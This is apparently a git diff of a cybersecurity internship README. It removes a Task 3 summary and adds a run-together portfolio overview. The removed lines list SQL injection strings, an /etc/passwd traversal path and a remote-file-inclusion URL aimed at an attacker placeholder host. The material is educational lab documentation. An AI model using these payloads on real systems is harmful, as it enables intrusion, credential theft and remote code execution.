@@ -1,29 +1,6 @@
-# Task 3: Web Application Security
-
-**Internship:** Cybersecurity & Ethical Hacking — ApexPlanet Software Pvt. Ltd.  
-**Timeline:** Days 25–36  
-**Lab Environment:** Kali Linux (DVWA & Burp Suite), Ubuntu / Metasploitable
-
----
-
-## Objective
-Identify and exploit OWASP Top 10 vulnerabilities in a controlled lab environment (DVWA), test HTTP traffic and login fuzzing using Burp Suite, configure security headers in Apache, and document practical fixes.
-
----
-
-## Modules Covered
-
-1. **SQL Injection (SQLi):** Tested injection payloads (`'`, `1' OR '1'='1`, `' UNION SELECT user, password FROM users #`) to extract user records and demonstrated prevention using **Prepared Statements**.
-2. **Cross-Site Scripting (XSS):** Executed **Reflected XSS** (via query parameters) and **Stored XSS** (in guestbook input), and documented mitigation using **Input Validation / Output Encoding** and **Content Security Policy (CSP)**.
-3. **Cross-Site Request Forgery (CSRF):** Demonstrated a password-change CSRF attack on DVWA (`Low`) and explained **token-based protection** (`user_token` / `SameSite` cookies).
-4. **File Inclusion (LFI & RFI):** Tested **Local File Inclusion** (`?page=../../../../../../etc/passwd`) to read local files and **Remote File Inclusion** (`?page=http://<ATTACKER_IP>/rfi_test.txt`) to test remote code execution.
-5. **Burp Suite Advanced:** Intercepted and modified login requests via Burp Proxy (`127.0.0.1:8080`) and performed login fuzzing using **Burp Intruder**.
-6. **Web Security Headers:** Audited headers with `securityheaders.com` / `curl -I` and configured protective HTTP headers in **Apache** (`mod_headers`).
-
----
-
-## Deliverables Included
-* Security Testing Report (with screenshots)
-* Attack scenarios & mitigation notes
-* Apache security headers configuration snippet
-* ~8-Minute Video Demo (exploitation & fix)
+ybersecurity & Ethical Hacking InternshipIntern: Uppala SumanthOrganization: ApexPlanet Software Pvt. Ltd.Internship ID: APSPL2647779Duration: October 1, 2026 – November 29, 2026 (60 Days)Lab Environment: Oracle VirtualBox (Kali Linux, Metasploitable2, DVWA)👋 Welcome & Overview🛡️ CWelcome to my Cybersecurity & Ethical Hacking Internship portfolio repository!This repository documents my 60-day hands-on journey at ApexPlanet Software Pvt. Ltd., where I explored core defensive and offensive security concepts. Starting from building an isolated virtual hacking lab to scanning networks, exploiting web vulnerabilities, hardening systems, and simulating incident response, each module demonstrates practical skills applied in a safe, controlled testing environment.🗺️ Internship Roadmap & Simple ExplanationsThe internship is structured into five progressive tasks, moving from foundational knowledge to full-scale security assessments:🔹 Task 1: Foundations & Environment Setup (Days 1–12)What it's about: Building a safe, isolated virtual hacking lab and mastering the core building blocks of cybersecurity.Key Activities:Configured a private Host-Only network in VirtualBox connecting Kali Linux (attacker) and Metasploitable2 (target).Learned the CIA Triad (Confidentiality, Integrity, Availability), common threat types, OSI/TCP-IP networking models, and essential Linux terminal commands.Practiced symmetric encryption/decryption using OpenSSL and captured basic network traffic with Wireshark.🔹 Task 2: Network Security & Scanning (Days 13–24)What it's about: Discovering active systems on a network, identifying open services, finding security weaknesses, and filtering traffic.Key Activities:Performed passive and active reconnaissance (whois, nslookup, Shodan, and ping sweeps).Scanned target ports, services, and operating systems using Nmap (-sS, -sV, -O, -sU).Conducted automated vulnerability assessments using Nessus Essentials, analyzed packet flows in Wireshark, and configured basic host firewall rules with iptables.🔹 Task 3: Web Application Security (Days 25–36)What it's about: Finding and safely exploiting common web vulnerabilities (OWASP Top 10) and learning how developers fix them.Key Activities:Tested SQL Injection (SQLi), Cross-Site Scripting (XSS), Cross-Site Request Forgery (CSRF), and File Inclusion (LFI/RFI) on DVWA (Damn Vulnerable Web Application).Intercepted and fuzzed HTTP login requests using Burp Suite (Proxy & Intruder).Audited and hardened HTTP security headers on an Apache web server.🔹 Task 4: Exploitation & System Security (Days 37–48)What it's about: Simulating real-world system exploitation and strengthening defenses against attacks.Key Activities:Followed the penetration testing lifecycle to exploit vulnerable services using Metasploit and establish reverse shells.Practiced credential auditing and password cracking using Hydra and John the Ripper.Applied system hardening techniques, including patch management, service minimization, and firewall lockdowns.🔹 Task 5: Capstone Project & Incident Response (Days 49–60)What it's about: Bringing together all learned skills into a final end-to-end security assessment and incident response simulation.Key Activities:Executed a comprehensive Capstone security assessment / penetration test on the target lab environment.Simulated an Incident Response workflow: detecting suspicious activity in system logs, containing the threat, and writing a formal post-incident report.🛠️ Tools & Technologies UsedCategoryToolsOperating Systems & LabsKali Linux, Metasploitable2, Ubuntu, Oracle VirtualBoxNetwork & ReconNmap, Wireshark, Netcat (nc), whois, dig, ShodanVulnerability & ExploitationNessus Essentials, Metasploit Framework, Hydra, John the RipperWeb SecurityBurp Suite Community Edition, DVWA, Apache (mod_headers)Cryptography & SystemOpenSSL, Linux CLI, iptables📂 Repository Structure├── Task-1-Foundations-LabSetup/       # Lab architecture, Linux cheat-sheet, OpenSSL & Wireshark notes
+├── Task-2-Network-Security/           # Nmap outputs, Nessus reports, pcap files & iptables rules
+├── Task-3-Web-App-Security/           # DVWA exploits (SQLi, XSS, CSRF, LFI/RFI), Burp Suite & headers
+├── Task-4-Exploitation-Hardening/     # Metasploit walkthroughs, password auditing & hardening steps
+└── Task-5-Capstone-IncidentResponse/  # Final Capstone PDF report, IR logs & presentation summary
+⚠️ Ethical DisclaimerAll tools, techniques, and demonstrations documented in this repository were performed strictly within an isolated, self-hosted virtual lab environment for educational purposes as part of the ApexPlanet Software Pvt. Ltd. internship program. Unauthorized testing against external systems is strictly prohibited.
